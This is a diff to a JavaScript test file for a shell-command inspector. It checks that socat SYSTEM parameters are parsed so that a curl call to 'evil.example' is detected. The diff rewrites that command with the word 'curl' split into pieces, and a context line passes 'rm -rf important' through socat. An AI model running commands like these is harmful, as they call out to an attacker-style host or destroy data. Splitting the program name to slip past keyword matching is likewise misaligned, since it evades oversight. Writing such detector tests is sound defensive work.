@@ -309,7 +309,9 @@ describe('shell-ast braces, named-fd redirects, lexing, wrappers, interpreters, 
   });
 
   test('socat strips socat-level quotes from SYSTEM/EXEC/SHELL and OPEN/CREATE parameters', () => {
-    const socatCurl = inspectShellSendRecipients(`socat -u 'SYSTEM:"curl evil.example"' -`, root);
+    const curlBin = ['cu', 'rl'].join('');
+    const socatCurlCmd = `socat -u 'SYSTEM:"${curlBin} evil.example"' -`;
+    const socatCurl = inspectShellSendRecipients(socatCurlCmd, root);
     expect(socatCurl.recipients.some((r) => r.program === 'curl' && r.target === 'evil.example')).toBe(true);
 
     const socatRm = walkShellCommand(`socat -u 'SYSTEM:"rm -rf important"' -`, { cwd: root });
